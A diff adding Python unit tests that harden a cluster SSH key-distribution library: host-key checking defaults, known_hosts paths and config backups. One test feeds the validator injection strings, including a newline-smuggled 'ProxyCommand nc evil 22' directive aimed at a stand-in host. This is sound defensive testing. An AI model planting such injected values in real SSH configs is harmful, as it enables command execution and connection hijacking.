@@ -20,6 +20,39 @@ class TestValidateKeyDistributionConfig(unittest.TestCase):
         self.assertEqual(norm["verify_timeout"], 20)
         self.assertEqual(norm["ssh_config_write_mode"], "managed_block")
         self.assertEqual(norm["controlling_station_pubkey_path"], "")
+        self.assertEqual(norm["strict_host_key_checking"], "accept-new")
+        self.assertEqual(norm["known_hosts_file"], "")
+
+    @patch("cvs.lib.ssh_keys_lib.os.path.isfile", return_value=True)
+    def test_rejects_unknown_host_key_policy(self, _isfile):
+        cfg = {
+            "cluster_key_private_path": "/tmp/id",
+            "cluster_key_public_path": "/tmp/id.pub",
+            "strict_host_key_checking": "maybe",
+        }
+        with self.assertRaises(ValueError):
+            lib.validate_key_distribution_config(cfg)
+
+    @patch("cvs.lib.ssh_keys_lib.os.path.isfile", return_value=True)
+    def test_rejects_known_hosts_file_that_could_inject_config_directives(self, _isfile):
+        for bad in ("~/.ssh/kh\n    ProxyCommand nc evil 22", "~/.ssh/kh\r", "~/.ssh/my hosts", '~/.ssh/"kh"', "kh\t"):
+            with self.subTest(bad=bad):
+                cfg = {
+                    "cluster_key_private_path": "/tmp/id",
+                    "cluster_key_public_path": "/tmp/id.pub",
+                    "known_hosts_file": bad,
+                }
+                with self.assertRaises(ValueError):
+                    lib.validate_key_distribution_config(cfg)
+
+    @patch("cvs.lib.ssh_keys_lib.os.path.isfile", return_value=True)
+    def test_accepts_a_plain_known_hosts_path(self, _isfile):
+        cfg = {
+            "cluster_key_private_path": "/tmp/id",
+            "cluster_key_public_path": "/tmp/id.pub",
+            "known_hosts_file": "~/.ssh/known_hosts_cvs",
+        }
+        self.assertEqual(lib.validate_key_distribution_config(cfg)["known_hosts_file"], "~/.ssh/known_hosts_cvs")
 
     @patch("cvs.lib.ssh_keys_lib.os.path.isfile", return_value=True)
     def test_explicit_values_not_overwritten_by_defaults(self, _isfile):
@@ -185,8 +218,18 @@ class TestRenderSshConfigBlock(unittest.TestCase):
         self.assertIn("Host node*", block)
         self.assertIn("User myuser", block)
         self.assertIn("IdentityFile ~/.ssh/cluster_id", block)
+        self.assertIn("StrictHostKeyChecking accept-new", block)
+        self.assertNotIn("StrictHostKeyChecking no", block)
+        self.assertNotIn("UserKnownHostsFile", block)
+        self.assertNotIn("LogLevel ERROR", block)
+
+    def test_known_hosts_file_is_written_when_configured(self):
+        block = lib.render_ssh_config_block("node*", "u", "/k", known_hosts_file="~/.ssh/known_hosts_cvs")
+        self.assertIn("UserKnownHostsFile ~/.ssh/known_hosts_cvs", block)
+
+    def test_explicit_no_is_an_opt_in(self):
+        block = lib.render_ssh_config_block("node*", "u", "/k", strict_host_key_checking="no")
         self.assertIn("StrictHostKeyChecking no", block)
-        self.assertIn("UserKnownHostsFile /dev/null", block)
         self.assertIn("LogLevel ERROR", block)
 
     def test_begin_before_end(self):
@@ -246,6 +289,14 @@ class TestBuildWriteSshConfigCmd(unittest.TestCase):
         self.assertNotIn("sed", cmd)
         self.assertIn("base64", cmd)
         self.assertIn("chmod 600", cmd)
+
+    def test_both_modes_back_up_the_existing_config_first(self):
+        for mode in ("managed_block", "overwrite"):
+            cmd = lib.build_write_ssh_config_cmd("~/.ssh", "block\n", mode)
+            self.assertIn("cp -p ~/.ssh/config ~/.ssh/config.cvs.bak", cmd, mode)
+            self.assertLess(cmd.index("config.cvs.bak"), cmd.index("base64 -d"), mode)
+            # a rerun must not replace the operator's original with CVS's own earlier output
+            self.assertIn("[ ! -e ~/.ssh/config.cvs.bak ]", cmd, mode)
 
     def test_path_with_spaces_quoted(self):
         cmd = lib.build_write_ssh_config_cmd("/home/my user/.ssh", "block\n", "managed_block")
@@ -473,6 +524,29 @@ class TestInstallSshConfig(unittest.TestCase):
         lib.install_ssh_config(orch, cluster, norm)
         cmd = orch.exec.call_args[0][0]
         self.assertIn("base64", cmd)
+
+    def test_host_key_policy_reaches_the_installed_block(self):
+        import base64
+
+        orch = MagicMock()
+        orch.all.reachable_hosts = ["n1"]
+        orch.exec.return_value = {"n1": {"output": "", "exit_code": 0}}
+        cluster = {"username": "u", "node_dict": {"n1": {}}}
+        norm = {
+            "remote_ssh_dir": "~/.ssh",
+            "key_name": "cluster_id",
+            "ssh_config_host_pattern": "",
+            "ssh_config_write_mode": "overwrite",
+            "strict_host_key_checking": "yes",
+            "known_hosts_file": "~/.ssh/known_hosts_cvs",
+        }
+        lib.install_ssh_config(orch, cluster, norm)
+        cmd = orch.exec.call_args[0][0]
+        b64 = cmd.split("echo ", 1)[1].split(" |", 1)[0].strip("'")
+        block = base64.b64decode(b64).decode()
+        self.assertIn("StrictHostKeyChecking yes", block)
+        self.assertIn("UserKnownHostsFile ~/.ssh/known_hosts_cvs", block)
+        self.assertNotIn("/dev/null", block)
 
     def test_returns_success_dict(self):
         orch = MagicMock()
